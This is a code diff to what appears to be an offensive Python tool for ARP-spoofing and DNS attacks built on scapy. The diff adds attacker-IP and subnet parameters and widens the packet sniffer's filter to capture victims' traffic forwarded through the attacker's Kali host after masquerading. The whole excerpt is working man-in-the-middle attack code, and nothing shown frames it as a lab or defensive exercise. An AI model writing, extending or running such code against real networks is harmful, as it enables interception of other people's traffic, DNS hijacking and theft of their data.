@@ -8,6 +8,7 @@ target's gateway mapping on exit.
 
 from __future__ import annotations
 
+import ipaddress
 import threading
 import time
 from dataclasses import dataclass
@@ -97,6 +98,8 @@ class ArpDnsParams:
     domain: str
     vps_ip: str
     ipv6_address: str = ""
+    attacker_ip: str = ""
+    subnet: str = ""
     arp_interval_s: float = 2.0
     mac_recheck_interval_s: float = 30.0
     pending_recheck_interval_s: float = 5.0
@@ -341,10 +344,23 @@ def run_arp_dns_attack(
         )
         scapy["sendp"](spoof, iface=params.iface, verbose=False)
 
+    filter_parts = [f"host {ip}" for ip in all_target_ips]
+    if params.attacker_ip:
+        if params.subnet:
+            net = ipaddress.IPv4Network(params.subnet, strict=False)
+            # Post-MASQUERADE forwarded packets have Kali's source IP, so
+            # `host <target>` alone misses them. Capture outbound traffic from
+            # Kali to off-subnet destinations too.
+            filter_parts.append(
+                f"(src host {params.attacker_ip} and "
+                f"not dst net {net.network_address} mask {net.netmask})"
+            )
+        else:
+            filter_parts.append(f"src host {params.attacker_ip}")
+    filter_parts.extend(["udp port 53", "arp"])
     sniffer = scapy["AsyncSniffer"](
         iface=params.iface,
-        filter=" or ".join(f"host {ip}" for ip in all_target_ips)
-        + " or udp port 53 or arp",
+        filter=" or ".join(filter_parts),
         prn=handle,
         store=False,
     )
